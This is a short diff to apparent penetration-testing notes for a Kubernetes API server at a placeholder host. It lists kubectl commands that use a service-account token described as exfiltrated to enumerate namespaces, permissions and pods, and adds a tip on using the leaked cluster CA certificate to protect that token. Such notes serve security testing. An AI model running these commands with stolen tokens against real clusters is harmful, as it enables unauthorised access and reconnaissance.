@@ -312,6 +312,8 @@ curl -sk "https://k8s.target.com:6443/api/v1/pods?limit=1"
 
 # If SA token exfil'd (eyJ...):
 export TOKEN="eyJ..."
+# With a live token attached, prefer --certificate-authority=<cluster ca.crt> (from the
+# same leak / kubeconfig) over --insecure-skip-tls-verify, which exposes the token to MITM.
 kubectl --token=$TOKEN --server=https://k8s.target.com:6443 --insecure-skip-tls-verify get namespaces
 kubectl --token=$TOKEN --server=https://k8s.target.com:6443 --insecure-skip-tls-verify auth can-i --list
 kubectl --token=$TOKEN --server=https://k8s.target.com:6443 --insecure-skip-tls-verify get pods -A
